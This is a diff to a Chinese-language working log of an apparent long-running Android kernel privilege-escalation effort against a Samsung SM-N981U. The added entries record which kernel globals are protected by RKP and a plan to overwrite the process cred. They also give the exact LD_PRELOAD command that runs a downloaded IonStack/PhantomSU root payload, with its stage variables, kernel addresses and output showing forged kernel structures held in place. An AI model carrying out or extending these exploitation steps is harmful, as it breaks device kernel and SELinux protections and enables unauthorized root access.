@@ -11245,3 +11245,49 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
 【已武装验证】每轮日志：lz-sel-kaslr pc=ffffff800c52eff8 tgt=ffffff800c52f000
 ★ 现在只等一次完整落地（实测落地率约 14%）⇒ getenforce 应为 Permissive（判据 B）。
 ```
+
+## A704（round 1347）★★ 静态全局路线判定：`.data` 被 RKP 保护（只读）⇒ 只能打 cred
+```
+【地址正确性已验证】sel_write_enforce 反汇编有 `adrp x0,0xffffff800c52f000` ⇒ selinux_state 就是这个地址。
+【但可写性是否定的】
+  · ELF LOAD 段只覆盖到 0xffffff800c36300c（.bss 末），selinux_state(0xc52f000) 在段外；
+  · A673 实测：写 0xffffff800ac2dfd0(in .data 段) 触发 fault=ffffff800ac2dfd0 WnR=1 ⇒ **该段运行期只读**（三星 RKP）；
+  · panic_on_oops(0xffffff800ac36bc8) 同在 .data 段 ⇒ 同样不可写。
+  ⇒ "写静态全局"路线（selinux_state / panic_on_oops / init_cred / inet6_protos）全部作废。
+【唯一可写的是我们已知地址的内核栈/slab】⇒ 必须拿到 cred（或 task）的堆地址。
+【泄漏现状】采样窗口内起 4 个 getuid 自旋线程后，票王占比 11.6%→56%；但 getuid-IP 精确过滤实测 n=0
+  （perf 采不到 in-func 的样本，与 A652 一致）⇒ 无法用 IP 精确锁定，只能靠票数。
+★ 下一步：用 CREDTEST2（形态c，干净返回 + 可识别 uid）在**修好的泄漏**下多跑几轮，
+  看 WATCH-UIDMAGIC 是否出现 —— 出现即证明票王就是本进程 cred。
+```
+
+## A705（round 1349）★★★ 同内核项目的 payload 在本机跑通了最难的一步（页面保持）
+```
+【来源】https://github.com/IcySakura/PhantomSU —— SM-G986U1 / **内核 4.19.113-27095354（与本机完全相同）**，
+  已实测 uid=0（A55_ROOT_PROOF uid=0 euid=0 gid=0）。
+  已下载并校验：libghostlock_s20.so sha256=1f58ad94ecc7e7c349a18ad3b172a907d0061df7c7c4c0df342c826fe83059fe（与仓库 pin 一致）
+  另从其 Release APK(v0.1+84) 取到 app_run_g49.sh / avc_client.sh / g49_wrapper.sh。
+
+【本机实测：holder 阶段成功（两次）】
+  cd /data/local/tmp/gl && LD_PRELOAD=./ionstack_preload.g49.so IONSTACK_KASLR_BASE=0xffffff8008080000 \
+    IONSTACK_STAGE=fops-page-hold IONSTACK_KS_COLLISIONS=16 IONSTACK_KS_THREADS=16 <其余按 app_run_g49.sh> \
+    /system/bin/toybox true
+  输出：
+    [+] stage fops-page-hold hold-ready base=ffffffc036b18000
+        fake_lock=ffffffc036b184d0 fake_w0=ffffffc036b193a0 fake_fops=ffffffc036b18180 binwrite=ffffffc036b1a180
+        fake_lock2=ffffffc036b1d180 ... fake_w7=ffffffc036b1de80
+    [*] reclaim-content-validate ok=1   [*] reclaim-content-gate spliced=4096 content_ok=1 order3_ok=1
+  ⇒ **IonStack 的"受控页保持 + 伪造 fops/lock/waiter"在本机 SM-N981U 上完全成立**（这是整条链最难的一步）。
+  ⇒ 同时说明：它自己的 p0 profile 在本机算出的 init_task=ffffffc002c2f9c0（线性别名）与本机符号一致。
+
+【卡点：catcher 阶段缺 helper】
+  IONSTACK_STAGE=fops-write-root + ROUTE=taskwork-native-setexec-shell-root：
+    reason=missing_arm_token      （补 IONSTACK_A59_NATIVE_SETEXEC_ARM_TOKEN 后消失）
+    reason=invalid_route_inputs   （补 0x 前缀的 EXPECT_FAKE_FOPS / FAKE_LOCK / a59_server 占位后仍在）
+  ⇒ 该 route 需要仓库里**被 gitignore 的四个 helper**（a59_server.so / a55_root_client /
+    ionstack_perf_target / libhybrid_exp32.so），Release APK 里也没有（只有 .so payload 和脚本）。
+【下一步（A706）】换 route 或直接驱动 payload 自带的 cred 路径：
+  二进制里存在 IONSTACK_CRED_ID0 / CRED_SAFE / CRED_KEEP_SID / CRED_CLEAR_RKP 与
+  cc-3-initcred-* / cc-4-cred-ptr / cred-inplace-* 等标记 —— 说明它能原地改 cred，
+  需要找到无需 a59 的 route 名或输入组合。
+```
